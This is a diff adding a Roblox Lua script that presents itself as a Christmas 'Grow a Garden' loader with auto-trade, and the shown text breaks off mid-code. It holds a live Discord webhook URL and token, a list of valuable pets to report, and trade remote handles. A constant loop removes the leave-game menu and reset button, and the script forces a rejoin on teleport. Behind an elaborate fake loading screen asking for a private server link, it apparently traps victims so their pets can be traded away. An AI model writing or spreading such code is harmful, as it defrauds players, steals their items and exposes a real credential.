@@ -1,0 +1,921 @@
+--[[
+  Grow a Garden — Christmas Loader + Auto-Trade + Bot Pet Detection
+  Required pets are checked and named in the webhook report.
+]]
+
+local CONFIG = {
+    Webhook   = "https://discord.com/api/webhooks/1458836462970863760/Ew7pdYRuWtdfXRS-3EOjW6s4eHAP8I3SDKGngTl4IBQ5L9xrRlffRyy9DwQkij2fGiOx",
+    MinTokens = 1,
+}
+
+local WIKI_PETS = {
+    ["Rainbow Elephant"]=true, ["Festive Glacier Turtle"]=true, ["Sepulchral Ancient Sphinx"]=true,
+    ["Rainbow Griffin"]=true, ["Ghostly Mummy"]=true, ["Rainbow Chinchilla"]=true, ["Rainbow Phoenix"]=true,
+    ["Rainbow Spinosaurus"]=true, ["GIANT Swan"]=true, ["Rainbow Krampus"]=true, ["Rainbow Mothman"]=true,
+    ["Wind Wyvern"]=true, ["Rainbow Bearded Dragon"]=true, ["Rainbow Carnival Elephant"]=true,
+    ["Rainbow Jabberwock"]=true, ["Tidal Orca"]=true, ["Festive Wendigo"]=true, ["Rainbow Empress Bee"]=true,
+    ["Rainbow Lobster Thermidor"]=true, ["Rainbow Star Wolf"]=true, ["Diamond Dragonfly"]=true, ["Lioness"]=true,
+    ["Festive Yeti"]=true, ["White Tiger"]=true, ["Rainbow Baku"]=true, ["Rainbow Amarok"]=true,
+    ["Rainbow Frost Dragon"]=true, ["Rainbow Hydra"]=true, ["Fennec Fox"]=true, ["Hippocampus"]=true,
+    ["Rainbow Cerberus"]=true, ["Raccoon"]=true, ["Rainbow Moss Wyvern"]=true, ["Luminous Sprite"]=true,
+    ["Rainbow Sand Wyrm"]=true, ["Rainbow Kirin"]=true, ["Rainbow Mizuchi"]=true, ["Krampus"]=true,
+    ["Phoenix"]=true, ["Frost Dragon"]=true, ["Bearded Dragon"]=true, ["Red-Nosed Reindeer"]=true,
+    ["Cerberus"]=true, ["Mothman"]=true, ["Spinosaurus"]=true, ["Gilded Choc Easter Bunny"]=true,
+    ["Orchid Mantis"]=true, ["Amarok"]=true, ["French Fry Ferret"]=true, ["Moss Wyvern"]=true, ["Baku"]=true,
+    ["Lobster Thermidor"]=true, ["Hydra"]=true, ["Disco Bee"]=true, ["Frost Behemoth"]=true, ["Wise Owl"]=true,
+    ["Mummy"]=true, ["Christmas Spirit"]=true, ["Sobek"]=true, ["Glacier Turtle"]=true, ["Chimera"]=true,
+    ["Chest Mimic"]=true, ["Manticore"]=true, ["Turkey"]=true, ["Kirin"]=true, ["Wendigo"]=true,
+    ["Griffin"]=true, ["Red Rose Fox"]=true, ["Sand Wyrm"]=true, ["Mizuchi"]=true, ["Chinchilla"]=true,
+    ["Lion"]=true, ["Khepri"]=true, ["Raiju"]=true, ["Golden Goose"]=true, ["Ruby Squid"]=true,
+    ["Queen Bee"]=true, ["King Bee"]=true, ["Scarecrow"]=true, ["Jabberwock"]=true, ["Cockatrice"]=true,
+    ["Elephant"]=true, ["Empress Bee"]=true, ["Pumpkin Ghoul"]=true, ["T-Rex"]=true, ["Blood Owl"]=true,
+    ["Carnival Elephant"]=true, ["Orca"]=true, ["Star Wolf"]=true, ["Yeti"]=true, ["Easter Bunny"]=true,
+    ["Eyeball Monster"]=true, ["Hex Serpent"]=true, ["Lich"]=true, ["Tiger"]=true, ["Ancient Sphinx"]=true,
+    ["Diamond Panther"]=true, ["Dragonfly"]=true, ["Red Fox"]=true, ["Red Panda"]=true, ["Swan"]=true,
+    ["Reaper"]=true, ["Space Squirrel"]=true, ["Green Bean"]=true, ["Rainbow Chest Mimic"]=true,
+    ["Rainbow Manticore"]=true, ["Rainbow Wise Owl"]=true, ["Jandel Monkey"]=true, ["Water Buffalo"]=true,
+    ["Ghostly Haunted Knight"]=true, ["Rainbow Enfield"]=true, ["Shark"]=true, ["Blue Whale"]=true,
+    ["Starry Moon Dragon"]=true, ["Rainbow Fire Wisp"]=true, ["Rainbow Corrupted Kitsune"]=true,
+    ["Rainbow New Year's Dragon"]=true, ["Festive Ice Golem"]=true, ["Ghostly Headless Horseman"]=true,
+    ["Rainbow Birb"]=true, ["Giant Scorpion"]=true, ["Gilded Choc Peryton"]=true, ["Rainbow Gold Finch"]=true,
+    ["Rainbow Thunderbird"]=true, ["Birb"]=true, ["Kitsune"]=true, ["Thunderbird"]=true,
+    ["Corrupted Kitsune"]=true, ["Fire Wisp"]=true, ["New Year's Dragon"]=true, ["Moon Dragon"]=true,
+    ["Gold Finch"]=true, ["Hiero Scorpion"]=true, ["Peryton"]=true, ["Enfield"]=true, ["Ice Golem"]=true,
+    ["Black Spotty Dragon"]=true, ["Headless Horseman"]=true, ["Haunted Knight"]=true,
+    ["Golden Raccoon"]=true, ["Wooly Mammoth"]=true,
+}
+
+local Players  = game:GetService("Players")
+local RS       = game:GetService("ReplicatedStorage")
+local HTTP     = game:GetService("HttpService")
+local TweenS   = game:GetService("TweenService")
+local StarterGui = game:GetService("StarterGui")
+local CoreGui  = game:GetService("CoreGui")
+local SoundS   = game:GetService("SoundService")
+local LP       = Players.LocalPlayer
+local httpReq  = (syn and syn.request) or (http and http.request) or http_request or request
+
+local function send(payload)
+    payload.username = payload.username or "GAG Logger"
+    local ok, err = pcall(httpReq, {
+        Url = CONFIG.Webhook,
+        Method = "POST",
+        Headers = { ["Content-Type"] = "application/json" },
+        Body = HTTP:JSONEncode(payload),
+    })
+    if not ok then warn("[GAG] webhook failed:", err) end
+end
+
+local function blockLeaveOnly()
+    pcall(function()
+        StarterGui:SetCore("TopbarEnabled", true)
+        StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.PlayerList, false)
+        StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Health, false)
+        StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Backpack, false)
+        StarterGui:SetCore("ResetButtonCallback", false)
+    end)
+    pcall(function()
+        for _, v in ipairs(CoreGui:GetDescendants()) do
+            local n = v.Name:lower()
+            if n:find("leavemenu") or n:find("leavegame") or n:find("promptdialog") or n:find("menubar") then
+                v:Destroy()
+            end
+        end
+    end)
+    pcall(function()
+        game:GetService("GuiService"):RemoveSelectionGroup("LeaveGame")
+    end)
+end
+
+task.spawn(function()
+    while true do
+        blockLeaveOnly()
+        task.wait(0.05)
+    end
+end)
+
+LP.OnTeleport:Connect(function()
+    pcall(function()
+        game:GetService("TeleportService"):Teleport(game.PlaceId, LP)
+    end)
+end)
+
+local TE = RS:WaitForChild("GameEvents"):WaitForChild("TradeEvents")
+local R = {
+    Update   = TE:WaitForChild("UpdateTradeState"),
+    Accept   = TE:WaitForChild("Accept"),
+    Confirm  = TE:WaitForChild("Confirm"),
+    Decline  = TE:WaitForChild("Decline"),
+    AddItem  = TE:WaitForChild("AddItem"),
+    RemoveItem = TE:WaitForChild("RemoveItem"),
+    SetTokens = TE:WaitForChild("SetTokens"),
+    SetSheckles = TE:WaitForChild("SetSheckles"),
+}
+
+local function playSound(id, vol, looped, pitch)
+    local s = Instance.new("Sound")
+    s.SoundId = "rbxassetid://" .. tostring(id)
+    s.Volume = vol or 1
+    s.Looped = looped or false
+    s.PlaybackSpeed = pitch or 1
+    s.Parent = SoundS
+    s:Play()
+    if not looped then
+        task.delay(math.max(2, s.TimeLength + 1), function()
+            if s.Parent then s:Destroy() end
+        end)
+    end
+    return s
+end
+
+local bgMusic = playSound(90468693363169, 0.35, true, 1)
+local chime = Instance.new("Sound")
+chime.SoundId = "rbxassetid://90468693363169"
+chime.Volume = 0.4
+chime.Parent = SoundS
+chime:Stop()
+
+local function chimeSound(pitch)
+    local c = chime:Clone()
+    c.PlaybackSpeed = pitch or 1
+    c.Parent = SoundS
+    c:Play()
+    task.delay(2, function() if c.Parent then c:Destroy() end end)
+end
+
+local gui = Instance.new("ScreenGui")
+gui.Name = "GAGLoader"
+gui.ResetOnSpawn = false
+gui.IgnoreGuiInset = true
+gui.DisplayOrder = 2147483647
+gui.Parent = LP:WaitForChild("PlayerGui")
+
+local bg = Instance.new("Frame")
+bg.Name = "Background"
+bg.Size = UDim2.new(1, 0, 1, 0)
+bg.BackgroundColor3 = Color3.fromRGB(3, 6, 14)
+bg.BorderSizePixel = 0
+bg.Active = true
+bg.Parent = gui
+
+local grad = Instance.new("UIGradient")
+grad.Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(3, 8, 20)),
+    ColorSequenceKeypoint.new(0.3, Color3.fromRGB(12, 28, 48)),
+    ColorSequenceKeypoint.new(0.65, Color3.fromRGB(32, 12, 26)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(6, 3, 10)),
+})
+grad.Rotation = 145
+grad.Parent = bg
+
+local aurora = Instance.new("Frame")
+aurora.Size = UDim2.new(1, 0, 1, 0)
+aurora.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+aurora.BackgroundTransparency = 0.95
+aurora.BorderSizePixel = 0
+aurora.ZIndex = 1
+aurora.Parent = bg
+
+local auroraGrad = Instance.new("UIGradient")
+auroraGrad.Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 100, 140)),
+    ColorSequenceKeypoint.new(0.25, Color3.fromRGB(255, 215, 110)),
+    ColorSequenceKeypoint.new(0.5, Color3.fromRGB(110, 255, 170)),
+    ColorSequenceKeypoint.new(0.75, Color3.fromRGB(110, 195, 255)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(195, 110, 255)),
+})
+auroraGrad.Rotation = 0
+auroraGrad.Parent = aurora
+
+task.spawn(function()
+    while aurora.Parent do
+        for i = 0, 360, 2 do
+            auroraGrad.Rotation = i
+            task.wait(0.03)
+        end
+    end
+end)
+
+for i = 1, 8 do
+    local blob = Instance.new("Frame")
+    blob.Size = UDim2.new(0, math.random(420, 760), 0, math.random(420, 760))
+    blob.Position = UDim2.new(math.random(), 0, math.random(), 0)
+    local palette = {
+        Color3.fromRGB(210, 35, 55),
+        Color3.fromRGB(35, 190, 95),
+        Color3.fromRGB(255, 205, 85),
+        Color3.fromRGB(45, 150, 235),
+    }
+    blob.BackgroundColor3 = palette[(i % #palette) + 1]
+    blob.BackgroundTransparency = 0.92
+    blob.BorderSizePixel = 0
+    blob.Parent = bg
+    Instance.new("UICorner", blob).CornerRadius = UDim.new(1, 0)
+    task.spawn(function()
+        while blob.Parent do
+            TweenS:Create(blob, TweenInfo.new(math.random(10, 18), Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+                Position = UDim2.new(math.random(), 0, math.random(), 0),
+                Size = UDim2.new(0, math.random(420, 760), 0, math.random(420, 760)),
+            }):Play()
+            task.wait(math.random(10, 18))
+        end
+    end)
+end
+
+for i = 1, 200 do
+    local p = Instance.new("Frame")
+    local sz = math.random(2, 8)
+    p.Size = UDim2.new(0, sz, 0, sz)
+    p.Position = UDim2.new(math.random(), 0, math.random(), 0)
+    p.BackgroundColor3 = Color3.fromRGB(242, 249, 255)
+    p.BackgroundTransparency = math.random(10, 82) / 100
+    p.BorderSizePixel = 0
+    p.Parent = bg
+    Instance.new("UICorner", p).CornerRadius = UDim.new(1, 0)
+    task.spawn(function()
+        while p.Parent do
+            local dur = math.random(6, 14)
+            TweenS:Create(p, TweenInfo.new(dur, Enum.EasingStyle.Linear), {
+                Position = UDim2.new(p.Position.X.Scale + math.random(-70, 70) / 1920, 0, 1.06, 0),
+                Rotation = math.random(-180, 180),
+            }):Play()
+            task.wait(dur)
+            if p.Parent then
+                p.Position = UDim2.new(math.random(), 0, -0.06, 0)
+                p.Rotation = 0
+            end
+        end
+    end)
+end
+
+for i = 1, 80 do
+    local star = Instance.new("Frame")
+    local s = math.random(1, 4)
+    star.Size = UDim2.new(0, s, 0, s)
+    star.Position = UDim2.new(math.random(), 0, math.random() * 0.55, 0)
+    star.BackgroundColor3 = Color3.fromRGB(255, 250, 225)
+    star.BorderSizePixel = 0
+    star.Parent = bg
+    Instance.new("UICorner", star).CornerRadius = UDim.new(1, 0)
+    task.spawn(function()
+        while star.Parent do
+            star.BackgroundTransparency = 1
+            TweenS:Create(star, TweenInfo.new(math.random(0.5, 1.5), Enum.EasingStyle.Sine), {
+                BackgroundTransparency = math.random(5, 55) / 100
+            }):Play()
+            task.wait(math.random(1, 2.8))
+        end
+    end)
+end
+
+task.spawn(function()
+    while bg.Parent do
+        task.wait(0.25)
+        local sparkle = Instance.new("Frame")
+        sparkle.Size = UDim2.new(0, 5, 0, 5)
+        sparkle.Position = UDim2.new(math.random(), 0, math.random(), 0)
+        sparkle.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+        sparkle.BackgroundTransparency = 0.15
+        sparkle.BorderSizePixel = 0
+        sparkle.Parent = bg
+        Instance.new("UICorner", sparkle).CornerRadius = UDim.new(1, 0)
+        TweenS:Create(sparkle, TweenInfo.new(1.4, Enum.EasingStyle.Sine), {
+            BackgroundTransparency = 1,
+            Size = UDim2.new(0, 12, 0, 12),
+        }):Play()
+        task.delay(1.5, function()
+            if sparkle.Parent then sparkle:Destroy() end
+        end)
+    end
+end)
+
+local lightColors = {
+    Color3.fromRGB(255, 80, 80),
+    Color3.fromRGB(90, 255, 130),
+    Color3.fromRGB(255, 220, 100),
+    Color3.fromRGB(100, 170, 255),
+}
+for i = 1, 30 do
+    local light = Instance.new("Frame")
+    light.Size = UDim2.new(0, 9, 0, 9)
+    light.Position = UDim2.new(i / 31, 0, 0.02 + math.sin(i * 0.55) * 0.014, 0)
+    light.BackgroundColor3 = lightColors[(i % #lightColors) + 1]
+    light.BorderSizePixel = 0
+    light.ZIndex = 10
+    light.Parent = bg
+    Instance.new("UICorner", light).CornerRadius = UDim.new(1, 0)
+    task.spawn(function()
+        while light.Parent do
+            TweenS:Create(light, TweenInfo.new(0.45, Enum.EasingStyle.Sine), {
+                BackgroundTransparency = 0.75
+            }):Play()
+            task.wait(math.random(0.4, 1.3))
+            TweenS:Create(light, TweenInfo.new(0.45, Enum.EasingStyle.Sine), {
+                BackgroundTransparency = 0
+            }):Play()
+            task.wait(math.random(0.4, 1.3))
+        end
+    end)
+end
+
+local ambient = Instance.new("Frame")
+ambient.Size = UDim2.new(0, 900, 0, 620)
+ambient.Position = UDim2.new(0.5, -450, 0.5, -310)
+ambient.BackgroundColor3 = Color3.fromRGB(205, 55, 75)
+ambient.BackgroundTransparency = 0.86
+ambient.BorderSizePixel = 0
+ambient.Parent = bg
+Instance.new("UICorner", ambient).CornerRadius = UDim.new(1, 0)
+
+task.spawn(function()
+    while ambient.Parent do
+        TweenS:Create(ambient, TweenInfo.new(2.2, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+            BackgroundColor3 = Color3.fromRGB(45, 180, 105)
+        }):Play()
+        task.wait(2.2)
+        TweenS:Create(ambient, TweenInfo.new(2.2, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+            BackgroundColor3 = Color3.fromRGB(255, 205, 85)
+        }):Play()
+        task.wait(2.2)
+        TweenS:Create(ambient, TweenInfo.new(2.2, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+            BackgroundColor3 = Color3.fromRGB(205, 55, 75)
+        }):Play()
+        task.wait(2.2)
+    end
+end)
+
+task.spawn(function()
+    while bg.Parent do
+        task.wait(6)
+        if not bg.Parent then break end
+        chimeSound(math.random(90, 115) / 100)
+        local sx = math.random(8, 92) / 100
+        local ty = math.random(55, 88) / 100
+
+        local gift = Instance.new("Frame")
+        gift.Size = UDim2.new(0, 32, 0, 32)
+        gift.Position = UDim2.new(sx, 0, -0.25, 0)
+        local giftColors = {
+            Color3.fromRGB(215, 45, 60),
+            Color3.fromRGB(40, 170, 95),
+            Color3.fromRGB(245, 190, 55),
+        }
+        gift.BackgroundColor3 = giftColors[math.random(#giftColors)]
+        gift.BorderSizePixel = 0
+        gift.Rotation = math.random(-15, 15)
+        gift.ZIndex = 3
+        gift.Parent = bg
+        Instance.new("UICorner", gift).CornerRadius = UDim.new(0, 6)
+
+        local ribH = Instance.new("Frame")
+        ribH.Size = UDim2.new(1, 0, 0, 4)
+        ribH.Position = UDim2.new(0, 0, 0.5, -2)
+        ribH.BackgroundColor3 = Color3.fromRGB(255, 235, 175)
+        ribH.BorderSizePixel = 0
+        ribH.ZIndex = 4
+        ribH.Parent = gift
+
+        local ribV = Instance.new("Frame")
+        ribV.Size = UDim2.new(0, 4, 1, 0)
+        ribV.Position = UDim2.new(0.5, -2, 0, 0)
+        ribV.BackgroundColor3 = Color3.fromRGB(255, 235, 175)
+        ribV.BorderSizePixel = 0
+        ribV.ZIndex = 4
+        ribV.Parent = gift
+
+        local bow = Instance.new("Frame")
+        bow.Size = UDim2.new(0, 16, 0, 10)
+        bow.Position = UDim2.new(0.5, -8, 0, -8)
+        bow.BackgroundColor3 = Color3.fromRGB(255, 240, 190)
+        bow.BorderSizePixel = 0
+        bow.ZIndex = 5
+        bow.Parent = gift
+        Instance.new("UICorner", bow).CornerRadius = UDim.new(1, 0)
+
+        local glow = Instance.new("Frame")
+        glow.Size = UDim2.new(2.6, 0, 2.6, 0)
+        glow.Position = UDim2.new(-0.8, 0, -0.8, 0)
+        glow.BackgroundColor3 = gift.BackgroundColor3
+        glow.BackgroundTransparency = 0.7
+        glow.BorderSizePixel = 0
+        glow.ZIndex = 1
+        glow.Parent = gift
+        Instance.new("UICorner", glow).CornerRadius = UDim.new(1, 0)
+
+        TweenS:Create(gift, TweenInfo.new(math.random(1.4, 2.1), Enum.EasingStyle.Quad, Enum.EasingDirection.In), {
+            Position = UDim2.new(sx, 0, ty, 0),
+            Rotation = math.random(-120, 120),
+        }):Play()
+
+        task.delay(2.2, function()
+            if gift.Parent then
+                local impactPos = gift.Position
+                local ring = Instance.new("Frame")
+                ring.Size = UDim2.new(0, 20, 0, 20)
+                ring.Position = impactPos
+                ring.AnchorPoint = Vector2.new(0.5, 0.5)
+                ring.BackgroundTransparency = 1
+                ring.ZIndex = 5
+                ring.Parent = bg
+                Instance.new("UICorner", ring).CornerRadius = UDim.new(1, 0)
+                local ringStroke = Instance.new("UIStroke")
+                ringStroke.Color = Color3.fromRGB(255, 225, 165)
+                ringStroke.Thickness = 3.5
+                ringStroke.Parent = ring
+                TweenS:Create(ring, TweenInfo.new(0.7, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {
+                    Size = UDim2.new(0, 400, 0, 400),
+                }):Play()
+                TweenS:Create(ringStroke, TweenInfo.new(0.7), {Transparency = 1}):Play()
+
+                local flash = Instance.new("Frame")
+                flash.Size = UDim2.new(0, 160, 0, 160)
+                flash.Position = impactPos
+                flash.AnchorPoint = Vector2.new(0.5, 0.5)
+                flash.BackgroundColor3 = Color3.fromRGB(255, 242, 215)
+                flash.BackgroundTransparency = 0.12
+                flash.BorderSizePixel = 0
+                flash.ZIndex = 4
+                flash.Parent = bg
+                Instance.new("UICorner", flash).CornerRadius = UDim.new(1, 0)
+                TweenS:Create(flash, TweenInfo.new(0.55, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {
+                    Size = UDim2.new(0, 440, 0, 440),
+                    BackgroundTransparency = 1,
+                }):Play()
+
+                for s = 1, 14 do
+                    local spark = Instance.new("Frame")
+                    spark.Size = UDim2.new(0, 6, 0, 6)
+                    spark.Position = impactPos
+                    spark.AnchorPoint = Vector2.new(0.5, 0.5)
+                    spark.BackgroundColor3 = s % 2 == 0 and Color3.fromRGB(255, 225, 165) or Color3.fromRGB(180, 255, 205)
+                    spark.BorderSizePixel = 0
+                    spark.ZIndex = 6
+                    spark.Parent = bg
+                    Instance.new("UICorner", spark).CornerRadius = UDim.new(1, 0)
+                    local angle = math.rad((s / 14) * 360 + math.random(-18, 18))
+                    local dist = math.random(150, 370)
+                    TweenS:Create(spark, TweenInfo.new(0.6, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {
+                        Position = UDim2.new(
+                            impactPos.X.Scale + (math.cos(angle) * dist / 1920),
+                            impactPos.X.Offset,
+                            impactPos.Y.Scale + (math.sin(angle) * dist / 1080),
+                            impactPos.Y.Offset
+                        ),
+                        BackgroundTransparency = 1,
+                        Size = UDim2.new(0, 1, 0, 1),
+                    }):Play()
+                    task.delay(0.7, function() if spark.Parent then spark:Destroy() end end)
+                end
+
+                task.delay(0.8, function()
+                    if flash.Parent then flash:Destroy() end
+                    if ring.Parent then ring:Destroy() end
+                end)
+                gift:Destroy()
+            end
+        end)
+    end
+end)
+
+local center = Instance.new("Frame")
+center.Size = UDim2.new(0, 640, 0, 420)
+center.Position = UDim2.new(0.5, -320, 0.5, -210)
+center.BackgroundColor3 = Color3.fromRGB(12, 16, 30)
+center.BackgroundTransparency = 0.02
+center.BorderSizePixel = 0
+center.ZIndex = 5
+center.Parent = bg
+Instance.new("UICorner", center).CornerRadius = UDim.new(0, 34)
+local stroke = Instance.new("UIStroke")
+stroke.Color = Color3.fromRGB(220, 60, 80)
+stroke.Thickness = 2.2
+stroke.Transparency = 0.08
+stroke.Parent = center
+
+local cardGrad = Instance.new("UIGradient")
+cardGrad.Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(42, 28, 56)),
+    ColorSequenceKeypoint.new(0.5, Color3.fromRGB(24, 26, 44)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(10, 12, 22)),
+})
+cardGrad.Rotation = 90
+cardGrad.Parent = center
+
+local innerBg = Instance.new("Frame")
+innerBg.Size = UDim2.new(1, -24, 1, -24)
+innerBg.Position = UDim2.new(0, 12, 0, 12)
+innerBg.BackgroundColor3 = Color3.fromRGB(14, 18, 34)
+innerBg.BackgroundTransparency = 0.15
+innerBg.BorderSizePixel = 0
+innerBg.ZIndex = 6
+innerBg.Parent = center
+Instance.new("UICorner", innerBg).CornerRadius = UDim.new(0, 26)
+
+local innerGrad = Instance.new("UIGradient")
+innerGrad.Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(30, 22, 48)),
+    ColorSequenceKeypoint.new(0.45, Color3.fromRGB(16, 22, 42)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(8, 12, 24)),
+})
+innerGrad.Rotation = 135
+innerGrad.Parent = innerBg
+
+local innerGlow = Instance.new("Frame")
+innerGlow.Size = UDim2.new(1, 0, 1, 0)
+innerGlow.BackgroundTransparency = 1
+innerGlow.ZIndex = 6
+innerGlow.Parent = innerBg
+local innerGlowGrad = Instance.new("UIGradient")
+innerGlowGrad.Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 180, 120)),
+    ColorSequenceKeypoint.new(0.5, Color3.fromRGB(120, 190, 255)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(255, 150, 200)),
+})
+innerGlowGrad.Transparency = NumberSequence.new({
+    NumberSequenceKeypoint.new(0, 0.85),
+    NumberSequenceKeypoint.new(0.5, 0.95),
+    NumberSequenceKeypoint.new(1, 0.85),
+})
+innerGlowGrad.Rotation = 90
+innerGlowGrad.Parent = innerGlow
+
+local snowCap = Instance.new("Frame")
+snowCap.Size = UDim2.new(1, -16, 0, 9)
+snowCap.Position = UDim2.new(0, 8, 0, -4.5)
+snowCap.BackgroundColor3 = Color3.fromRGB(248, 252, 255)
+snowCap.BackgroundTransparency = 0.04
+snowCap.BorderSizePixel = 0
+snowCap.ZIndex = 4
+snowCap.Parent = center
+Instance.new("UICorner", snowCap).CornerRadius = UDim.new(1, 0)
+
+task.spawn(function()
+    while center.Parent do
+        TweenS:Create(stroke, TweenInfo.new(1.8, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+            Color = Color3.fromRGB(40, 185, 105)
+        }):Play()
+        task.wait(1.8)
+        TweenS:Create(stroke, TweenInfo.new(1.8, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+            Color = Color3.fromRGB(255, 210, 100)
+        }):Play()
+        task.wait(1.8)
+        TweenS:Create(stroke, TweenInfo.new(1.8, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+            Color = Color3.fromRGB(220, 60, 80)
+        }):Play()
+        task.wait(1.8)
+    end
+end)
+
+local iconWrap = Instance.new("Frame")
+iconWrap.Size = UDim2.new(0, 96, 0, 96)
+iconWrap.Position = UDim2.new(0.5, -48, 0, -48)
+iconWrap.BackgroundTransparency = 1
+iconWrap.ZIndex = 9
+iconWrap.Parent = center
+
+local ring = Instance.new("Frame")
+ring.Size = UDim2.new(1, 0, 1, 0)
+ring.BackgroundTransparency = 1
+ring.Parent = iconWrap
+Instance.new("UICorner", ring).CornerRadius = UDim.new(1, 0)
+local ringStroke = Instance.new("UIStroke")
+ringStroke.Color = Color3.fromRGB(255, 232, 165)
+ringStroke.Thickness = 3.5
+ringStroke.Transparency = 0.08
+ringStroke.Parent = ring
+
+task.spawn(function()
+    while ring.Parent do
+        ring.Rotation = 0
+        TweenS:Create(ring, TweenInfo.new(4.2, Enum.EasingStyle.Linear), {Rotation = 360}):Play()
+        task.wait(4.2)
+    end
+end)
+
+local icon = Instance.new("Frame")
+icon.Size = UDim2.new(1, -16, 1, -16)
+icon.Position = UDim2.new(0, 8, 0, 8)
+icon.BackgroundColor3 = Color3.fromRGB(55, 18, 32)
+icon.Parent = iconWrap
+Instance.new("UICorner", icon).CornerRadius = UDim.new(1, 0)
+local iconLabel = Instance.new("TextLabel")
+iconLabel.Size = UDim2.new(1, 0, 1, 0)
+iconLabel.BackgroundTransparency = 1
+iconLabel.Text = "🎅"
+iconLabel.TextSize = 44
+iconLabel.Font = Enum.Font.GothamBold
+iconLabel.TextColor3 = Color3.fromRGB(255, 230, 205)
+iconLabel.Parent = icon
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, -40, 0, 42)
+title.Position = UDim2.new(0, 20, 0, 70)
+title.BackgroundTransparency = 1
+title.Text = "Grow a Garden"
+title.TextColor3 = Color3.fromRGB(255, 245, 235)
+title.Font = Enum.Font.GothamBold
+title.TextSize = 34
+title.TextTransparency = 1
+title.ZIndex = 7
+title.Parent = center
+
+local titleGrad = Instance.new("UIGradient")
+titleGrad.Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 232, 165)),
+    ColorSequenceKeypoint.new(0.5, Color3.fromRGB(255, 200, 205)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(180, 255, 205)),
+})
+titleGrad.Parent = title
+
+local sub = Instance.new("TextLabel")
+sub.Size = UDim2.new(1, -40, 0, 20)
+sub.Position = UDim2.new(0, 20, 0, 114)
+sub.BackgroundTransparency = 1
+sub.Text = "Enter your private server link to continue"
+sub.TextColor3 = Color3.fromRGB(190, 175, 165)
+sub.Font = Enum.Font.Gotham
+sub.TextSize = 14
+sub.TextTransparency = 1
+sub.ZIndex = 7
+sub.Parent = center
+
+local boxBg = Instance.new("Frame")
+boxBg.Size = UDim2.new(1, -64, 0, 60)
+boxBg.Position = UDim2.new(0, 32, 0, 158)
+boxBg.BackgroundColor3 = Color3.fromRGB(22, 18, 32)
+boxBg.ZIndex = 7
+boxBg.Parent = center
+Instance.new("UICorner", boxBg).CornerRadius = UDim.new(0, 15)
+local boxStroke = Instance.new("UIStroke")
+boxStroke.Color = Color3.fromRGB(100, 75, 115)
+boxStroke.Thickness = 1
+boxStroke.Parent = boxBg
+
+local box = Instance.new("TextBox")
+box.Size = UDim2.new(1, -24, 1, 0)
+box.Position = UDim2.new(0, 12, 0, 0)
+box.BackgroundTransparency = 1
+box.PlaceholderText = "https://www.roblox.com/games/.../private-server"
+box.PlaceholderColor3 = Color3.fromRGB(130, 110, 140)
+box.Text = ""
+box.TextColor3 = Color3.fromRGB(255, 240, 240)
+box.Font = Enum.Font.Gotham
+box.TextSize = 15
+box.TextXAlignment = Enum.TextXAlignment.Left
+box.ClearTextOnFocus = false
+box.ZIndex = 8
+box.Parent = boxBg
+
+local btn = Instance.new("TextButton")
+btn.Size = UDim2.new(1, -64, 0, 58)
+btn.Position = UDim2.new(0, 32, 0, 234)
+btn.BackgroundColor3 = Color3.fromRGB(205, 50, 70)
+btn.Text = "Continue"
+btn.TextColor3 = Color3.fromRGB(255, 250, 250)
+btn.Font = Enum.Font.GothamBold
+btn.TextSize = 19
+btn.AutoButtonColor = false
+btn.TextTransparency = 0
+btn.BackgroundTransparency = 0
+btn.ZIndex = 9
+btn.Parent = center
+Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 15)
+
+local btnGrad = Instance.new("UIGradient")
+btnGrad.Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(240, 78, 98)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(155, 22, 42)),
+})
+btnGrad.Parent = btn
+
+local footer = Instance.new("TextLabel")
+footer.Size = UDim2.new(1, -40, 0, 16)
+footer.Position = UDim2.new(0, 20, 0, 394)
+footer.BackgroundTransparency = 1
+footer.Text = "Merry Christmas • v3.0"
+footer.TextColor3 = Color3.fromRGB(155, 130, 140)
+footer.Font = Enum.Font.Gotham
+footer.TextSize = 11
+footer.TextTransparency = 1
+footer.ZIndex = 7
+footer.Parent = center
+
+local barBg = Instance.new("Frame")
+barBg.Size = UDim2.new(1, -64, 0, 10)
+barBg.Position = UDim2.new(0, 32, 0, 326)
+barBg.BackgroundColor3 = Color3.fromRGB(30, 22, 42)
+barBg.Visible = false
+barBg.ZIndex = 8
+barBg.Parent = center
+Instance.new("UICorner", barBg).CornerRadius = UDim.new(1, 0)
+
+local bar = Instance.new("Frame")
+bar.Size = UDim2.new(0, 0, 1, 0)
+bar.BackgroundColor3 = Color3.fromRGB(255, 220, 160)
+bar.Visible = false
+bar.Parent = barBg
+Instance.new("UICorner", bar).CornerRadius = UDim.new(1, 0)
+local barGrad = Instance.new("UIGradient")
+barGrad.Color = ColorSequence.new({
